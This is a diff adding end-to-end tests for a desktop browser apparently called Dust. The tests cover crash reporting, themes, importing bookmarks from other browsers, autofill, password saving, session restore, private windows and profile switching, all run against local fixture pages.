+    await run(await ui(), `setTimeout(() => { throw new TypeError("https://secret.example/me") }); 0`); const script = await until("mistake in the page", () => had("script")); same([script.place.endsWith(":TypeError"), JSON.stringify(problems).includes("secret")], [true, false], "place without the words");
+    await go(base + "/second", "Second"); cdp(await site("/second"), "Page.crash"); same((await until("page ended", () => had("page"))).place, "page", "page");
+    await stop(); for (const [end, place] of [["1", /^src\/problems\.rs:\d+$/], ["2", /^c0000005:dust.*\.exe\+[0-9a-f]+$/]]) {
+      problems = []; process.env.BROWSER_TEST_END = end; const mine = spawn(exe, ["--data-dir", dir], { stdio: "ignore", env: { ...process.env, BROWSER_TEST_BACKGROUND: "1", BROWSER_TEST_STORE: base } }); await until("ended", () => mine.exitCode !== null || mine.signalCode !== null, 15000); delete process.env.BROWSER_TEST_END; await until("released", async () => (await sleep(1500), true));
+      await launch(); const s = await until("told later", () => had("stopped")); if (!place.test(s.place)) throw new Error(s.place); await until("nothing left", () => left() === 0); await stop();
+    }
+    problems = []; process.env.BROWSER_TEST_START_MS = "0"; await launch(); await settingsAt("privacy"); await run(await ui(), `[...document.querySelectorAll("[role=switch]")].find(n => n.getAttribute("aria-label") === "Report Dust's problems").click()`); await until("off", async () => (await update()).problems === false); await sleep(1500); problems = []; await stop(); await launch(); await sleep(2000); same([problems.length, left()], [0, 0], "off is off");
+    delete process.env.BROWSER_TEST_START_MS; await send("update", { do: "problems", on: true }); takesProblems = false;
+  });
+  const frame = async () => run(await ui(), `getComputedStyle(document.documentElement).getPropertyValue("--strip")`), setLook = async change => run(await ui(), `setLook(look => { ${change} })`);
+  await test("the themes change the whole look, and the window and tabs have shapes", async () => {
+    await send("panel", { name: "customize" }); await until("themes", async () => run(await ui(), `document.querySelectorAll("#panel .theme").length >= 12`)); const before = await frame();
+    await run(await ui(), `[...document.querySelectorAll("#panel .theme")].find(n => n.textContent.includes("Ember")).click()`); await until("other colours", async () => await frame() !== before); await run(await ui(), `[...document.querySelectorAll("#panel .theme")].find(n => n.textContent.includes("Dust")).click()`); await until("Dust again", async () => await frame() === before); await send("panel", { name: null });
+    await go(base, "Home"); const wide = async () => run(await site("127.0.0.1"), "innerWidth"), floating = await wide(); await setLook(`look.style.frame = "full"`); await until("edge to edge", async () => await wide() === floating + 16);
+    for (const tabs of ["joined", "line", "pill"]) { await setLook(`look.style.tabs = "${tabs}"`); await until(tabs, async () => run(await ui(), `document.documentElement.dataset.tabs === "${tabs}"`)); }
+    await setLook(`look.style.frame = "float"`); await until("floating", async () => await wide() === floating);
+  });
   await test("Dust suggests itself as the usual browser, and waits when told to", async () => {
     await stop(); process.env.BROWSER_TEST_DEFAULT = "other"; await launch(); await until("line", async () => run(await ui(), `!$("suggest").hidden && $("suggest-yes").textContent === "Choose Dust"`)); await shot("suggest-default"); await click("#suggest-later"); await until("gone", async () => run(await ui(), `$("suggest").hidden`));
     await stop(); await launch(); same((await update()).ask, "", "waits"); await send("choose", { choice: { default_after: 0 } }); await until("again", async () => (await update()).ask === "default"); await click("#suggest-never"); await until("gone for good", async () => (await update()).ask === "");
     await settingsAt("updates"); same(await run(await ui(), `$("options").textContent.includes("Choose Dust")`), true, "still in the settings"); await stop(); process.env.BROWSER_TEST_DEFAULT = "ours"; await launch(); await settingsAt("updates"); await until("ours", async () => run(await ui(), `$("options").textContent.includes("Dust is your default browser.")`)); delete process.env.BROWSER_TEST_DEFAULT;
+  });
+}
+part = 22;
+if (!withKeys && (!wantedPart || wantedPart === 22)) {
+  await test("bookmarks, history and open tabs come in from other browsers, each profile into its own, and go out again", async () => {
+    const { makeBrowsers } = await import("./browsers.mjs"); const theirs = path.join(dir, "theirs"), made = makeBrowsers(theirs), before = made.files(); try {
+    process.env.BROWSER_TEST_BROWSERS = theirs; await stop(); await launch();
+    const box = async () => run(await ui(), `$("bring")?.innerText ?? ""`), look = async () => { await send("shortcut", { name: "settings" }); await until("settings", async () => run(await ui(), `!!$("options")`)); await run(await ui(), `openSection("bring")`); await until("found", async () => (await box()).includes("Work")); };
+    const press = async (words, n = 0) => run(await ui(), `[...$("bring").querySelectorAll("button")].filter(b => b.textContent === ${JSON.stringify(words)})[${n}].click()`);
+    const flip = async name => run(await ui(), `document.querySelector('#bring input[aria-label="${name}"]').click()`);
+    const kept = (...at) => JSON.parse(fs.readFileSync(path.join(dir, ...at), "utf8"));
+    await go(base, "Home"); await send("shortcut", { name: "favorite" }); await until("own bookmark", async () => (await state()).favorite);
+    await look(); const found = await box(); await shot("bring-found");
+    for (const part of ["Chrome \u00b7 Home", "Chrome \u00b7 Work", "Firefox \u00b7 fox", "Bookmarks: 4 \u00b7 Visits: 2 \u00b7 Open tabs: 2", "Bookmarks: 1 \u00b7 Visits: 1"]) if (!found.includes(part)) throw new Error(`${part} is not in: ${found}`);
+    // Into this profile, without one website.
+    await flip("Firefox \u00b7 fox"); await flip("Chrome \u00b7 Work"); await press("All into this one");
+    await run(await ui(), `{ const i = $("bring-leave"); i.value = "https://www.bank.test/x"; i.dispatchEvent(new Event("input")); }`); await press("Bring in");
+    await until("brought", async () => (await box()).includes("Take out again")); await shot("bring-done");
+    same((await state()).favorites.map(f => [f.title, f.folder ?? ""]), [["Home", ""], ["Home 1", ""], ["Home 2", "News"], ["Home 3", "News / Local"], ["Shared", ""]], "bookmarks");
+    const visits = kept("history.json").map(p => p.url); same([visits.includes("https://read.test/a"), visits.some(u => /bank|frame|hop/.test(u))], [true, false], "history");
+    same(kept("groups.json").list.map(g => [g.name, g.color, g.tabs.length]), [["Trip", "green", 1], ["Tabs from Chrome \u00b7 Home", "blue", 1]], "groups");
+    await press("Bring in"); await until("a second time", async () => (await box()).includes("Nothing new. \u00b7 Already here: 4")); same(kept("groups.json").list.length, 2, "no group twice");
+    // The folder in the bar opens the panel with it.
+    await send("set_look", { look: { ...(await state()).look, bookmarks_bar: true } }).catch(() => {}); await until("the folder in the bar", async () => run(await ui(), `!!document.querySelector("#bookmark-row .folder")`)); await run(await ui(), `document.querySelector("#bookmark-row .folder").click()`);
+    await until("unfolded", async () => run(await ui(), `[...document.querySelectorAll("#panel-list details[open] .row")].length === 2`)); await shot("bring-folders"); await send("panel", { name: null });
+    await look(); await press("Take out again"); await until("out", async () => (await state()).favorites.length === 1);
+    same([kept("history.json").some(p => p.url.includes("read.test")), kept("groups.json").list.length, kept("brought.json").length], [false, 0, 0], "taken out");
+    // Every profile into one of its own, while the other browser is open.
+    await flip("Firefox \u00b7 fox"); await flip("Chrome \u00b7 Work"); await press("A profile for each"); await press("Bring in");
+    await until("three profiles", async () => (await state()).profiles.length === 4); await until("all", async () => (await box()).includes("\u2192 fox"));
+    const id = async name => (await state()).profiles.find(p => p.name === name).id;
+    same(kept("Profiles", await id("fox"), "favorites.json").map(f => [f.title, f.folder]), [["Fox page", "Outer / Inner"]], "from Firefox");
+    same(kept("Profiles", await id("Work"), "favorites.json").length, 4, "from an open browser"); same((await state()).favorites.length, 1, "this one stays as it was");
+    await press("Bring in"); await until("again", async () => (await box()).split("Nothing new.").length === 4); same((await state()).profiles.length, 4, "no profile twice");
+    same(made.files(), before, "their own files"); same(fs.readdirSync(dir).filter(f => f.startsWith("bring-")), [], "copies");
+    const file = path.join(dir, "marks.html"); fs.writeFileSync(file, '<DL><DT><H3>Files</H3><DL><DT><A HREF="https://file.test/">From a file</A></DL></DL>'); process.env.BROWSER_TEST_PICK = file; await stop(); await launch(); await look();
+    await press("Choose file"); await until("from the file", async () => (await state()).favorites.some(f => f.title === "From a file" && f.folder === "Files")); } finally { made.close(); delete process.env.BROWSER_TEST_PICK; delete process.env.BROWSER_TEST_BROWSERS; }
+  });
+  await stop();
+}
+
+part = 21;
+if (!withKeys && (!wantedPart || wantedPart === 21)) {
+  const visit = async (url,title) => {
+    const s=await state(),old=(await targets()).find(t=>t.url===s.address);
+    if(old)await run(old,"globalThis.__oldVisit=true").catch(()=>{});
+    await go(url,title);
+    await until("fresh document at "+url,async()=>{const t=(await targets()).find(t=>t.url===url);return t&&await run(t,'document.readyState === "complete" && !globalThis.__oldVisit')});
+  };
+  const press = async (target, selector) => {
+    await until("element "+selector,()=>run(target,`!!document.querySelector(${JSON.stringify(selector)})`));
+    const [x,y] = await run(target, `(r=>[r.left+r.width/2,r.top+r.height/2])(document.querySelector(${JSON.stringify(selector)}).getBoundingClientRect())`);
+    for(const type of ["mousePressed","mouseReleased"]) await cdp(target,"Input.dispatchMouseEvent",{type,x,y,button:"left",clickCount:1});
+    await sleep(120);
+  };
+  const enter = async (target, selector, text) => {
+    await press(target,selector);
+    await until("focused "+selector,async()=>{if(await run(target,`document.activeElement === document.querySelector(${JSON.stringify(selector)})`))return true;await press(target,selector);return false});
+    for(const c of text)await cdp(target,"Input.dispatchKeyEvent",{type:"char",text:c});
+    same(await run(target,`document.querySelector(${JSON.stringify(selector)}).value`),text,"trusted typing in "+selector);
+  };
+  await test("Dust autofill saves sealed values, filters while typing, fills only the selected field and can be disabled", async () => {
+    await send("set_autofill",{on:true});await visit(base+"/contact","Contact");let t=await site("/contact");
+    await enter(t,"#email","ada@example.test");await enter(t,"#city","Cairo");await enter(t,"#card","4111111111111111");await press(t,"#go");
+    const file=path.join(dir,"form-fill.json");await until("saved ordinary values",()=>fs.existsSync(file)&&JSON.parse(fs.readFileSync(file,"utf8")).length===2).catch(async e=>{console.log("      form diagnostic",JSON.stringify({enabled:(await state()).settings.autofill,keys:fs.existsSync(file)?JSON.parse(fs.readFileSync(file,"utf8")).map(e=>e.key):[],page:await run(t,"location.pathname")}));throw e});
+    const saved=fs.readFileSync(file,"utf8");same([saved.includes("ada@example"),saved.includes("Cairo"),saved.includes("411111"),saved.includes("credit_card")],[false,false,false,false],"sealed values and no card");
+    await visit(base+"/contact","Contact");t=await site("/contact");await press(t,"#email");await popupOpen("ada@example.test");same(await run(await popup(),"shownType"),"form_fill","Dust's dropdown");await shotPopup("dust-autofill");
+    await inMenu('document.querySelector(".form-fill .item").click()');await until("chosen email filled",()=>run(t,'document.querySelector("#email").value === "ada@example.test" && document.querySelector("#city").value === ""'));
+    await press(t,"#city");await popupOpen("Cairo");await cdp(t,"Input.dispatchKeyEvent",{type:"keyDown",key:"ArrowDown",windowsVirtualKeyCode:40});await popupKey("ArrowDown",40);await popupKey("Enter",13);await until("chosen city filled with keyboard",()=>run(t,'document.querySelector("#city").value === "Cairo"'));
+    await visit(base+"/contact","Contact");t=await site("/contact");await enter(t,"#email","zz");await sleep(250);same(await popupText(),"","no mismatched suggestion");
+    await send("set_autofill",{on:false});await visit(base+"/contact","Contact");t=await site("/contact");await press(t,"#email");await sleep(200);same(await popupText(),"","disabled");await send("set_autofill",{on:true});
+  });
+  await test("Dust autofill survives a forced stop, stays on its origin, and suggestions can be removed", async () => {
+    await stop();await launch();await visit(base+"/contact","Contact");let t=await site("/contact");await press(t,"#email");await popupOpen("ada@example.test");await send("new_tab");
+    await visit(`http://localhost:${port}/contact`,"Contact");t=await site("localhost");await press(t,"#email");await sleep(250);same(await popupText(),"","another origin sees none");
+    await visit(base+"/contact","Contact");t=await site("127.0.0.1");await press(t,"#email");await popupOpen("ada@example.test");await inMenu('document.querySelector(".form-fill-row > .icon").click()');
+    await until("suggestion deleted",()=>JSON.parse(fs.readFileSync(path.join(dir,"form-fill.json"),"utf8")).every(e=>e.key!=="email"));
+  });
+  await test("a dynamically inserted login offers the floating save card without reloading and can reopen it from the bar", async () => {
+    await visit(base+"/spa-login","SPA Login");const t=await site("/spa-login");await press(t,"#begin");await enter(t,"#user","dynamic-user");await enter(t,"#pass","local-fixture-secret");await press(t,"#go");
+    await popupOpen("Let Dust remember");same(await run(await popup(),"shownType"),"save_password","floating card");await shotPopup("dust-save-password");await popupKey("Escape",27);await popupGone();
+    await until("save bar",async()=>run(await ui(),'!!document.querySelector("#dialog[data-kind=password-review]") && !$("dialog").hidden'));
+    await send("password_review");await popupOpen("Let Dust remember");await inMenu('document.querySelector(".password-save .primary").click()');
+    await until("password stored",()=>fs.existsSync(path.join(dir,"passwords.json"))&&JSON.parse(fs.readFileSync(path.join(dir,"passwords.json"),"utf8")).logins.some(l=>l.user==="dynamic-user"));
+    await visit(base+"/login","Login");const login=await site("/login");await press(login,"#user");await popupOpen("dynamic-user");await inMenu('document.querySelector(".account").dispatchEvent(new PointerEvent("pointerdown",{bubbles:true,button:0}))');
+    await until("login filled",()=>run(login,'document.querySelector("#user").value === "dynamic-user" && document.querySelector("#pass").value === "local-fixture-secret"'));
+  });
+  await test("a two-page login keeps the username for the password step", async () => {
+    await visit(base+"/username-step","Username step");let t=await site("/username-step");await enter(t,"#user","step-user");await press(t,"#go");
+    t=await until("password step",async()=>(await targets()).find(t=>t.url===base+"/password-step"));await enter(t,"#pass","step-fixture-secret");await press(t,"#go");
+    await popupOpen("Let Dust remember");same(await run(await popup(),'document.querySelector(".password-save .box").value'),"step-user","name survived document navigation");
+    await inMenu('document.querySelector(".password-save .primary").click()');await until("step login saved",()=>JSON.parse(fs.readFileSync(path.join(dir,"passwords.json"),"utf8")).logins.some(l=>l.user==="step-user"));
+  });
+  await test("View source has Dust's find and wrap controls", async () => {
+    await visit(base+"/many","Many");const t=await site("/many");
+    const [x,y]=await run(t,'(r=>[r.left+r.width/2,r.top+r.height/2])(document.querySelector("p").getBoundingClientRect())');
+    await until("context menu",async()=>{if((await popupText()).includes("View source"))return true;for(const type of ["mousePressed","mouseReleased"])await cdp(t,"Input.dispatchMouseEvent",{type,x,y,button:"right",clickCount:1});await sleep(200);return false});
+    await pick("View source");
+    try {
+      await until("source tab",async()=>(await state()).view==="source");const source=await ui();
+      await until("source tools",()=>run(source,'!!document.getElementById("dust-source-tools")'));
+      same(await run(source,'document.querySelector("#dust-source-tools input").type'),"search","find control");
+      await run(source,'document.querySelector("#dust-source-tools button").click()');same(await run(source,'document.querySelector("#dust-source-tools button").getAttribute("aria-pressed")'),"true","wrap control");
+      same(await run(source,'document.querySelector("#source-code").value.includes("<title>Many</title>")'),true,"original HTML resource");
+      await run(source,'(n=>{n.value="words to find";n.dispatchEvent(new Event("input"))})(document.querySelector("#source-find"))');
+      same(await run(source,'(n=>n.value.slice(n.selectionStart,n.selectionEnd))(document.querySelector("#source-code"))'),"words to find","find selects source text");
+      await shot("dust-source",source);
+    } finally {await send("close_tab",{id:(await state()).active})}
+  });
+  await test("tabs, internal pages, blank group members and the active tab survive End Task and a normal close", async () => {
+    await send("choose",{choice:{stay_ready:false}});await send("new_tab");await visit(base+"/second","Second");
+    await send("tab_menu",{id:(await state()).active,x:50,y:30});await popupOpen("Add to new group");await pick("Add to new group");await popupOpen("Ungroup");await popupKey("Escape",27);
+    const group=(await state()).groups.at(-1).id;await send("new_tab");const blank=(await state()).active;await send("move_tab",{id:blank,to:(await state()).tabs.length-1,group});
+    await send("new_tab");await go("dust://passwords");const before=await until("internal tab active",async()=>{const s=await state();return s.view==="passwords"&&s});
+    await until("whole session persisted",()=>JSON.parse(fs.readFileSync(path.join(dir,"session.json"),"utf8")).urls.length===before.tabs.length);
+    await stop();await launch();same((await state()).tabs.length,before.tabs.length,"all tabs after End Task");same((await state()).view,"passwords","active internal page");same((await state()).tabs.filter(t=>t.group).length,before.tabs.filter(t=>t.group).length,"group members");
+    await send("shortcut",{name:"close_window"});await until("normal close",()=>child.exitCode!==null);sockets.clear();await released();await launch();same((await state()).tabs.length,before.tabs.length,"all tabs after normal close");same((await state()).view,"passwords","active page after normal close");
+  });
+  await test("private windows neither offer nor retain ordinary form entries", async () => {
+    const file=path.join(dir,"form-fill.json"),before=fs.existsSync(file)?fs.readFileSync(file,"utf8"):"";
+    await send("shortcut",{name:"private_window"});
+    const target=await until("private window",async()=>{for(const t of await uis())if(await run(t,'!!state && state.private').catch(()=>false))return t});
+    front=(await uis()).findIndex(t=>t.id===target.id);
+    try {
+      await visit(base+"/contact-private","Private contact");const t=await site("/contact-private");await press(t,"#email");await sleep(200);same(await popupText(),"","no saved suggestion in private");
+      await enter(t,"#email","private-fixture@example.test");await press(t,"#go");await until("submitted privately",async()=>new URL((await state()).address).pathname==="/second");
+      same(fs.existsSync(file)?fs.readFileSync(file,"utf8"):"",before,"no private entry stored");
+    } finally {await send("shortcut",{name:"close_window"});front=0;await until("private window closed",async()=>(await uis()).length===1)}
+  });
+  await test("homepage search border and shadow can be enabled independently or both removed", async () => {
+    await send("new_tab");const original=(await state()).look;
+    const target=await ui();await cdp(target,"DOM.enable");await cdp(target,"CSS.enable");const doc=await cdp(target,"DOM.getDocument"),node=await cdp(target,"DOM.querySelector",{nodeId:doc.result.root.nodeId,selector:"#home-search"});
+    // Off-screen Windows occlusion pauses compositor transitions. Check their
+    // settled styles and force focus without taking the user's real keyboard.
+    await run(target,'$("home-search").style.transition="none"');await cdp(target,"CSS.forcePseudoState",{nodeId:node.result.nodeId,forcedPseudoClasses:["focus","focus-visible"]});
+    for(const [border,shadow] of [[false,false],[true,false],[false,true],[true,true]]) {
+      await send("set_look",{look:{...original,style:{...original.style,search_border:border,search_shadow:shadow}}});
+      await until("theme choice applied",async()=>{const s=await state();return s.look.style.search_border===border&&s.look.style.search_shadow===shadow});
+      const result=await run(target,'(()=>{const s=getComputedStyle($("home-search"));return {shadow:s.boxShadow,border:s.borderTopColor,outline:s.outlineWidth,outlineStyle:s.outlineStyle}})()');
+      same(result.shadow!=="none",shadow,"shadow choice");same(result.border!=="rgba(0, 0, 0, 0)",border,"border choice");
+      if(!border&&!shadow)same(result.outline==="0px"||result.outlineStyle==="none",true,"plain input has no extra outer ring");
+    }
+    await send("set_look",{look:original});
+    await cdp(target,"CSS.forcePseudoState",{nodeId:node.result.nodeId,forcedPseudoClasses:[]});await run(target,'$("home-search").style.removeProperty("transition")');
+  });
+  await test("cold profile switching preserves isolation and first-tab and warm-switch latency stay bounded", async () => {
+    const own=debugPort;await send("profile_add",{name:"Latency fixture",color:"green",open:false});
+    const profile=await until("new profile",async()=>(await state()).profiles.find(p=>p.name==="Latency fixture")?.id);
+    const switchTo=async(id,port)=>{const at=Date.now();await send("profile_switch",{id});debugPort=port;await until("profile visible",async()=>{const t=await ui();return t&&await run(t,`!!state && state.profile.id === ${JSON.stringify(id)} && !document.hidden`)},15000);return Date.now()-at};
+    const cold=await switchTo(profile,own+50),started=Date.now(),before=(await state()).tabs.length;
+    await send("new_tab");await until("first added tab",async()=>(await state()).tabs.length===before+1);const tabMs=Date.now()-started;
+    await visit(base+"/contact","Contact");await press(await site("/contact"),"#city");await sleep(200);same(await popupText(),"","other profile has no suggestion");
+    const back=await switchTo("first",own),warm=await switchTo(profile,own+50);await switchTo("first",own);
+    console.log(`      cold profile ${cold} ms; first new tab ${tabMs} ms; back ${back} ms; warm switch ${warm} ms`);
+    if(cold>10000||tabMs>1500||back>2500||warm>2500)throw Error("profile or new-tab latency exceeded its test budget");
   });
 }
 } catch (e) { failed++; console.log(e.message); } finally {
